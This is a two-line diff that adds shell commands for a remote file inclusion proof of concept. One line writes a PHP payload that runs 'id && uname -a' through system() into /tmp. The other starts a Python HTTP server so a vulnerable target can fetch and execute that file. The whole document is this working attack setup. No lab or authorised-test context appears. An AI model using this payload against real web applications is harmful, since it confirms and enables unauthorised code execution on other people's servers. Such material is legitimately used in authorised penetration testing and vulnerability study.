@@ -1,0 +1,2 @@
+echo '<?php echo "<h3>RFI Code Execution Verified</h3>"; system("id && uname -a"); ?>' > /tmp/rfi_poc.txt
+cd /tmp && python3 -m http.server 8000
